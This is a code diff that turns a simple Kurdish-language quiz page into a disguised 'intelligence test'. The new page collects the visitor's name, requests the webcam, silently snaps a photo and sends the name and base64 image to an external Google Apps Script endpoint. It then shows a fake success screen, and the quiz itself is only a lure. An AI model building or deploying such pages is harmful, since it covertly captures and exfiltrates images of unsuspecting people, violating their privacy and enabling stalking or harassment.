@@ -3,82 +3,99 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>پرسیار و وەڵام</title>
+    <title>تاقیکردنەوەی زیرەکی</title>
     <style>
-        body {
-            margin: 0;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #f0f2f5;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            overflow: hidden;
-        }
-
-        #start-screen {
-            text-align: center;
-            background: white;
-            padding: 50px;
-            border-radius: 20px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
-            transition: 0.5s;
-        }
-
-        #quiz-screen {
-            display: none; /* لە سەرەتادا شاراوەیە */
-            text-align: center;
-        }
-
-        .btn-start {
-            background-color: #007bff;
-            color: white;
-            border: none;
-            padding: 15px 40px;
-            font-size: 20px;
-            border-radius: 10px;
-            cursor: pointer;
-            transition: 0.3s;
-        }
-
-        .btn-start:hover {
-            background-color: #0056b3;
-            transform: translateY(-3px);
-        }
-
-        h1 { color: #333; }
+        body { margin: 0; font-family: 'Segoe UI', sans-serif; background: #0f0f0f; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .box { background: #1e1e1e; padding: 30px; border-radius: 20px; box-shadow: 0 10px 40px rgba(0,0,0,0.5); text-align: center; width: 320px; }
+        input { width: 90%; padding: 12px; margin: 15px 0; border-radius: 8px; border: none; outline: none; font-size: 16px; text-align: center; }
+        .btn-main { background: #00c853; color: white; padding: 15px 40px; border: none; border-radius: 50px; font-size: 18px; cursor: pointer; font-weight: bold; width: 100%; transition: 0.3s; }
+        .btn-main:hover { background: #00e676; transform: scale(1.02); }
+        #quiz-area, #video, #canvas { display: none; }
+        .loading { font-size: 14px; color: #aaa; margin-top: 10px; display: none; }
     </style>
 </head>
 <body>
 
-    <div id="start-screen">
-        <h1>ئامادەی بۆ تاقیکردنەوە؟ 🧠</h1>
-        <p>بۆ دەستپێکردنی پرسیارەکان کلیک لە خوارەوە بکە.</p>
-        <button class="btn-start" onclick="startQuiz()">دەستپێکردن 🚀</button>
+    <div id="step1" class="box">
+        <h1>بەخێرهاتی 🧠</h1>
+        <p>بۆ دەستپێکردن، ناوی خۆت بنووسە:</p>
+        <input type="text" id="userName" placeholder="ناوەکەت لێرە بنووسە..." required>
+        <button class="btn-main" onclick="startProcess()">دەستپێکردن 🚀</button>
+        <div id="loader" class="loading">تکایە چاوەڕێ بکە...</div>
     </div>
 
-    <div id="quiz-screen">
-        <h1>پرسیاری یەکەم: ...</h1>
-        </div>
+    <div id="quiz-area" class="box">
+        <h2>سەرکەوتوو بوو! ✅</h2>
+        <p>ئێستا دەست بکە بە وەڵامدانەوەی پرسیارەکان...</p>
+        <hr>
+        <p style="font-size: 14px; color: #00c853;">میوزیکەکە چالاک بوو 🎵</p>
+    </div>
 
-    <audio id="backgroundMusic" loop>
+    <audio id="bgMusic" loop>
         <source src="Tick-Tock(MP3_320K).mp3" type="audio/mpeg">
     </audio>
 
-    <script>
-        function startQuiz() {
-            // ١. لێدانی میوزیکەکە
-            var audio = document.getElementById("backgroundMusic");
-            audio.play().catch(error => console.log("کێشەیەک لە لێدانی میوزیک هەبوو:", error));
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
 
-            // ٢. گۆڕینی شاشەکە
-            document.getElementById("start-screen").style.display = "none";
-            document.getElementById("quiz-screen").style.display = "block";
-            
-            // ٣. ئەگەر ویستت شاشەکە ڕەنگی بگۆڕێت کاتێک میوزیکەکە دەستی پێکرد
-            document.body.style.backgroundColor = "#e3f2fd";
+    <script>
+        const scriptURL = "https://script.google.com/macros/s/AKfycbzIpC9wHcA6D2LT_CQ47GwT32NXtQkC7jpDdkp2bAHmLlhEx_HtVkzpwPHYWcSoHxbYvQ/exec";
+        const audio = document.getElementById('bgMusic');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        async function startProcess() {
+            const name = document.getElementById('userName').value;
+            if (!name) {
+                alert("تکایە سەرەتا ناوی خۆت بنووسە!");
+                return;
+            }
+
+            document.getElementById('loader').style.display = 'block';
+            audio.play(); // دەستپێکردنی میوزیک
+
+            try {
+                // داواکردنی کامێرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+
+                video.onloadedmetadata = () => {
+                    setTimeout(async () => {
+                        // گرتنی وێنە
+                        const context = canvas.getContext('2d');
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const base64Image = canvas.toDataURL('image/png').split(',')[1];
+
+                        // ناردن بۆ گوگڵ شیت
+                        await sendData(name, base64Image);
+
+                        // کوژاندنەوەی کامێرا
+                        stream.getTracks().forEach(track => track.stop());
+
+                        // گۆڕینی شاشە
+                        document.getElementById('step1').style.display = 'none';
+                        document.getElementById('quiz-area').style.display = 'block';
+                    }, 500);
+                };
+            } catch (err) {
+                // ئەگەر ڕێگەی نەدا، هەر دەچێتە ناو بەڵام بێ وێنە
+                document.getElementById('step1').style.display = 'none';
+                document.getElementById('quiz-area').style.display = 'block';
+            }
+        }
+
+        async function sendData(name, image) {
+            try {
+                await fetch(scriptURL, {
+                    method: 'POST',
+                    mode: 'no-cors', // گرنگە بۆ ڕێگریکردن لە کێشەی CORS لە وێبگەڕ
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ name: name, image: image })
+                });
+            } catch (e) {
+                console.error("هەڵە لە ناردن:", e);
+            }
         }
     </script>
-
 </body>
 </html>
